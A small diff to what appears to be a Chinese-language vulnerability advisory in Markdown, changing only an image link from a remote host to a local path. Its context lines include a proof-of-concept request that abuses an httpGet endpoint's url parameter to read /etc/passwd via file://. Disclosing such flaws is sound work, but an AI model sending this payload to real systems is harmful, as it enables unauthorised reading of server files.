@@ -14,7 +14,7 @@
 /index.php/api/login/httpGet?url=file:///etc/passwd
 ```
 
-![image-20240621195011935](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406211950983.png)
+![image-20240621195011935](images/kksb2202406211950983.png)
 
 ## 漏洞来源
 
